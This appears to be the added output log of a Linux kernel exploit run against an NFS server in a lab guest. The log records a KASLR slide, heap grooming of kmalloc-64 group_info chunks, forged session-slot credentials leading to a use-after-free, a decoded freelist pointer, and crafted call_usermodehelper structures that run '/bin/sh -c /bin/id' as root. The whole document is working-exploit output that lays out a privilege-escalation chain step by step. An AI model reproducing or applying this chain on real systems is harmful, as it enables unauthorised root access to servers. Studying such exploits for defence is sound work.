@@ -1,0 +1,122 @@
+P0| _text=0xffffffff9be00000 slide=0x1ae00000 call_usermodehelper_exec_work=0xffffffff9be9cdc0 (kallsyms) expected 0xffffffff9be9cdc0
+P0| code at cumh: 0f 1f 44 00 00 55 48 89
+P0| rodata 0xffffffff9ce753d1: b'/bin/sh\x00p' OK
+P0| client c0180a6bc007f42b carrier session c0180a6bc007f42b0100000000000000 (control socket)
+P0| RECLAIM_COMPLETE st=0
+P0| OPEN sanity st=0 (opensid c0180a6bc007f42b0200000000000000, fh 01000701e905020000000000f8e0ee1594e18f650000000000000000ea050200b20f816c)
+P1| victim session c0180a6bc007f42b0300000000000000 slots=84 maxreqs=84 primed=84 fail=0
+P1| session @ 0xffff971cb6b0e800 ; 84 slots ; 84 carry a live 14-gid group_info
+P1| kmalloc-64 page 0xffff971c82386000: 1/64 chunks are live 14-gid group_infos, longest run 1
+P1| kmalloc-64 page 0xffff971c8261d000: 1/64 chunks are live 14-gid group_infos, longest run 1
+P1| kmalloc-64 page 0xffff971c82944000: 8/64 chunks are live 14-gid group_infos, longest run 2
+P1| kmalloc-64 page 0xffff971c82e5e000: 1/64 chunks are live 14-gid group_infos, longest run 1
+P1| kmalloc-64 page 0xffff971c82ec9000: 1/64 chunks are live 14-gid group_infos, longest run 1
+P1| kmalloc-64 page 0xffff971c82f07000: 59/64 chunks are live 14-gid group_infos, longest run 31
+P1| kmalloc-64 page 0xffff971c82f29000: 2/64 chunks are live 14-gid group_infos, longest run 1
+P1| kmalloc-64 page 0xffff971c83bbe000: 1/64 chunks are live 14-gid group_infos, longest run 1
+P1| kmalloc-64 page 0xffff971c8d997000: 9/64 chunks are live 14-gid group_infos, longest run 1
+P1| kmalloc-64 page 0xffff971cb6b60000: 1/64 chunks are live 14-gid group_infos, longest run 1
+P1| page 0xffff971c82f07000, run of 31 chunks (idx 2..32)
+P1| chosen A=0xffff971c82f07780 (chunk 30) S=0xffff971c82f077c0 T=0xffff971c82f07800 ; slot owners [8, 54, 42]
+P1|   0xffff971c82f07780 usage=1 gid_index=8
+P1|   0xffff971c82f077c0 usage=1 gid_index=54
+P1|   0xffff971c82f07800 usage=1 gid_index=42
+P2F| vehicle c0180a6bc007f42b0400000000000000 slots=12 primed=12 (0-gid creds => kmalloc-8, no kmalloc-64 noise) fail=0
+P2F| session @ 0xffff971c82ad6e00 ; 1/12 forgeable (src->dest) slot pairs
+P2F| forge src slot[7]@0xffff971c829864e0 -> dst slot[3]@0xffff971c82986540 cr_principal=0xffff971c82f07780 st=0 verify=OK
+P2F| safe_check: all 12 non-forged slot creds are free-path safe
+P2F| DESTROY (one-op) -> 0 ; A=0xffff971c82f07780 freed, freepointer bytes at +0x20: a3cb6a2d048e29ac
+P2| conn landed at A=0xffff971c82f07780 after 56 single-conn socket(s)
+P2|   xp=0xffff971c8da75000 ses=0xffff971c829000c0 cb=0xffffffffc07ede10 flags=1 pers=0xffff971c82900158/0xffff971c82900158
+P2|   xpt_users head 0xffff971c8da751e0: next=0xffff971c82f07798 prev=0xffff971c82f07798 (A+0x18=0xffff971c82f07798)
+P2|   singleton xpt_users (next == prev == A+0x18): True
+P2|   S=0xffff971c82f077c0 still a live 14-gid group_info: True (usage=1, gid_index=54)
+P2|   T=0xffff971c82f07800 still a live 14-gid group_info: True (usage=1, gid_index=42)
+P3| conn A=0xffff971c82f07780: cn_persession=0xffff971c82900158/0xffff971c82900158 cn_xprt=0xffff971c8da75000 u.list=0xffff971c8da751e0/0xffff971c8da751e0 cb=0xffffffffc07ede10 flags=1
+P3| layout_A: 58 01 90 82 1c 97 ff ff 58 01 90 82 1c 97 ff ff 00 50 a7 8d 1c 97 ff ff e0 51 a7 8d 1c 97 ff ff e0 51 a7 8d 1c 97 ff ff c0 cd e9 9b ff ff ff ff 00 00 00 00 01 41 00 00 00 00 00 00 00 00 00 00
+P3| layout_S: d1 53 e7 9c ff ff ff ff 00 78 f0 82 1c 97 ff ff 18 78 f0 82 1c 97 ff ff 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 01 00 00 00 00 53 00 00
+P3| layout_T: d1 53 e7 9c ff ff ff ff 20 78 f0 82 1c 97 ff ff 24 78 f0 82 1c 97 ff ff 00 00 00 00 00 00 00 00 2d 63 00 08 2f 62 69 6e 2f 69 64 3e 2f 68 6f 6d 65 2f 6c 61 62 2f 50 57 4e 45 44 00 00 00 00 00
+P3| layout_T carries argv[]=path/-c/cmd, cmd=b'/bin/id>/home/lab/PWNED' at T+0x24, argv=0xffff971c82f07800 envp=0xffff971c82f07818 path=0xffffffff9ce753d1 (rodata)
+P3F| vehicle c0180a6bc007f42b3d00000000000000 slots=12 primed=12 (0-gid creds => kmalloc-8, no kmalloc-64 noise) fail=0
+P3F| session @ 0xffff971c82ad6600 ; 1/12 forgeable (src->dest) slot pairs
+P3F| vehicle c0180a6bc007f42b3e00000000000000 slots=16 primed=16 (0-gid creds => kmalloc-8, no kmalloc-64 noise) fail=0
+P3F| session @ 0xffff971c82ad6e00 ; 5/16 forgeable (src->dest) slot pairs
+P3F| forge src slot[12]@0xffff971c8d9952a0 -> dst slot[0]@0xffff971c8d995300 cr_principal=0xffff971c82f07800 st=0 verify=OK
+P3F| forge src slot[15]@0xffff971c8d9955a0 -> dst slot[6]@0xffff971c8d995600 cr_principal=0xffff971c82f077c0 st=0 verify=OK
+P3F| forge src slot[2]@0xffff971c8d995de0 -> dst slot[8]@0xffff971c8d995e40 cr_principal=0xffff971c82f07780 st=0 verify=OK
+P3F| safe_check: all 16 non-forged slot creds are free-path safe
+P3F| DESTROY_SESSION (one-op) -> 0 ; free order 0xffff971c82f07800 0xffff971c82f077c0 0xffff971c82f07780
+P3F|   0xffff971c82f07800: 8 bytes changed at [32, 33, 34, 35, 36, 37, 38, 39] (freed)
+P3F|   0xffff971c82f077c0: 8 bytes changed at [32, 33, 34, 35, 36, 37, 38, 39] (freed)
+P3F|   0xffff971c82f07780: 8 bytes changed at [32, 33, 34, 35, 36, 37, 38, 39] (freed)
+P3| freelist: stored(0xffff971c82f07780)=0x53d61918af9abc63 -> next 0xffff971c82f077c0, random'=0xc5e7e8631fd345c ; stored(0xffff971c82f077c0)=0x13d61918af9ab3a3 -> next 0xffff971c82f07800, random''=0xc5e7e8631fd345c ; match=True
+P3| freelist tail from 0xffff971c82f07800 (after A,S,T): 1 chunks: 0xffff971c82f07800
+P3| A holds layout_A after 3 OPEN(s)
+P3| sprayed 5 64-byte OPEN owner names ; chunk kinds now [('A', 'A'), ('S', 'S'), ('T', 'T')]
+RS| 0xffff971c82f077c0 holds layout_S (0 step(s))
+RT| 0xffff971c82f07800 holds layout_T (0 step(s))
+RA| 0xffff971c82f07780 holds layout_A (0 step(s))
+    [kcore] A = 0xffff971c82f07780 (kind=A) 0xffff971c82f07780:
+      +000  58 01 90 82 1c 97 ff ff 58 01 90 82 1c 97 ff ff X.......X.......
+      +010  00 50 a7 8d 1c 97 ff ff e0 51 a7 8d 1c 97 ff ff .P.......Q......
+      +020  e0 51 a7 8d 1c 97 ff ff c0 cd e9 9b ff ff ff ff .Q..............
+      +030  00 00 00 00 02 41 00 00 00 00 00 00 00 00 00 00 .....A..........
+    [kcore] S = 0xffff971c82f077c0 (kind=S) 0xffff971c82f077c0:
+      +000  d1 53 e7 9c ff ff ff ff 00 78 f0 82 1c 97 ff ff .S.......x......
+      +010  18 78 f0 82 1c 97 ff ff 00 00 00 00 00 00 00 00 .x..............
+      +020  00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 ................
+      +030  00 00 00 00 00 00 00 00 03 01 00 00 00 53 00 00 .............S..
+    [kcore] T = 0xffff971c82f07800 (kind=T) 0xffff971c82f07800:
+      +000  d1 53 e7 9c ff ff ff ff 20 78 f0 82 1c 97 ff ff .S...... x......
+      +010  24 78 f0 82 1c 97 ff ff 00 00 00 00 00 00 00 00 $x..............
+      +020  2d 63 00 1d 2f 62 69 6e 2f 69 64 3e 2f 68 6f 6d -c../bin/id>/hom
+      +030  65 2f 6c 61 62 2f 50 57 4e 45 44 00 00 00 00 00 e/lab/PWNED.....
+P3| xpt_users head 0xffff971c8da751e0: next=0xffff971c82f07798 prev=0xffff971c82f07798 (A+0x18=0xffff971c82f07798) -> consistent
+P3| A fields: list=0xffff971c8da751e0/0xffff971c8da751e0 cb=0xffffffff9be9cdc0(call_usermodehelper_exec_work) flags=0 complete=0x0
+P4| pre-trigger state
+    [kcore] 0xffff971c82f07780 0xffff971c82f07780:
+      +000  58 01 90 82 1c 97 ff ff 58 01 90 82 1c 97 ff ff X.......X.......
+      +010  00 50 a7 8d 1c 97 ff ff e0 51 a7 8d 1c 97 ff ff .P.......Q......
+      +020  e0 51 a7 8d 1c 97 ff ff c0 cd e9 9b ff ff ff ff .Q..............
+      +030  00 00 00 00 02 41 00 00 00 00 00 00 00 00 00 00 .....A..........
+    [kcore] 0xffff971c82f077c0 0xffff971c82f077c0:
+      +000  d1 53 e7 9c ff ff ff ff 00 78 f0 82 1c 97 ff ff .S.......x......
+      +010  18 78 f0 82 1c 97 ff ff 00 00 00 00 00 00 00 00 .x..............
+      +020  00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 ................
+      +030  00 00 00 00 00 00 00 00 03 01 00 00 00 53 00 00 .............S..
+    [kcore] 0xffff971c82f07800 0xffff971c82f07800:
+      +000  d1 53 e7 9c ff ff ff ff 20 78 f0 82 1c 97 ff ff .S...... x......
+      +010  24 78 f0 82 1c 97 ff ff 00 00 00 00 00 00 00 00 $x..............
+      +020  2d 63 00 1d 2f 62 69 6e 2f 69 64 3e 2f 68 6f 6d -c../bin/id>/hom
+      +030  65 2f 6c 61 62 2f 50 57 4e 45 44 00 00 00 00 00 e/lab/PWNED.....
+    [kcore] xpt_users head 0xffff971c8da751e0:
+      +000  98 77 f0 82 1c 97 ff ff 98 77 f0 82 1c 97 ff ff .w.......w......
+P4| preflight head.next == A+0x18                                  OK
+P4| preflight head.prev == A+0x18                                  OK
+P4| preflight A.list.next == head                                  OK
+P4| preflight A.list.prev == head                                  OK
+P4| preflight A.callback == call_usermodehelper_exec_work          OK
+P4| preflight A.complete (u+0x20 == A+0x38) == 0                   OK
+P4| preflight S.path == /bin/sh                                    OK
+P4| preflight S.argv == T                                          OK
+P4| preflight S.envp == T+0x18 (a NULL)                            OK
+P4| preflight S.wait == 0                                          OK
+P4| preflight S.init == 0                                          OK
+P4| preflight S.cleanup == 0                                       OK
+P4| preflight T.argv[0] == /bin/sh                                 OK
+P4| preflight T.argv[1] == T+0x20 ("-c")                           OK
+P4| preflight T.argv[2] == T+0x24 (cmd)                            OK
+P4| preflight T.argv[3] == NULL                                    OK
+P4| preflight T[0x20] == "-c\0"                                    OK
+P4| preflight T[0x24] == cmd b'/bin/id>/home/lab/PWNED'            OK
+P4| preflight rodata[0xffffffff9ce753d1] == "/bin/sh\0"            OK
+P4| closing socket X only (xprt 0xffff971c8da75000), 524 dmesg lines before
+P4| proof file /home/lab/PWNED -> 'uid=0(root) gid=0(root) groups=0(root)\n'
+P4| 0 new dmesg lines, 0 suspicious
+P4| post 0xffff971c82f07780: 58 01 90 82 1c 97 ff ff 58 01 90 82 1c 97 ff ff 00 50 a7 8d 1c 97 ff ff 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 c1 da 9d ff ff ff ff
+P4| post 0xffff971c82f077c0: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 03 01 00 00 00 53 00 00
+P4| post 0xffff971c82f07800: d1 53 e7 9c ff ff ff ff 20 78 f0 82 1c 97 ff ff 24 78 f0 82 1c 97 ff ff 00 00 00 00 00 00 00 00 2d 63 00 1d 2f 62 69 6e 2f 69 64 3e 2f 68 6f 6d 65 2f 6c 61 62 2f 50 57 4e 45 44 00 00 00 00 00
+P4| A+0x18/+0x20 after the walk: 0x0/0x0 (list_del_init leaves self-links)
+P4| guest alive after the trigger: 0
+P4| *** SUCCESS: /bin/sh -c '/bin/id>/home/lab/PWNED' ran as root ***
+[*] done in 3.8s, phase 4, 56 sockets open, report experiments/chain_fable.json
